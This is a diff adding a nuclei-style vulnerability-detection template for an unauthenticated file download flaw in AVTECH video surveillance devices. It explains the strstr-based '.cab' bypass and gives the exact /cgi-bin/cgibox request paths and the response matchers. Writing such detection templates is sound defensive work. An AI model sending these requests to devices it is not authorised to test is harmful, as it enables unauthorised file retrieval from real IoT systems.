@@ -1,0 +1,37 @@
+id: avtech-unauth-file-download
+name: AVTECH Video Surveillance Product - Unauthenticated File Download
+author: ritikchaddha
+severity: high
+description: AVTECH video surveillance products unauthenticated file download from web root through /cgi-bin/cgibox, Since the .cab string is verified by the strstr method, the file download can be realized by adding ?.cab at the end of the file name.
+tags:
+- exposure
+- avtech
+- unauth
+- download
+- iot
+- vuln
+- nuclei
+info:
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /cgi-bin/cgibox?.cab
+  - /cgi-bin/cgibox?/nobody
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - ELF
+    - ddns_avtech_final
+  - type: word
+    part: header
+    words:
+    - text/plain
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
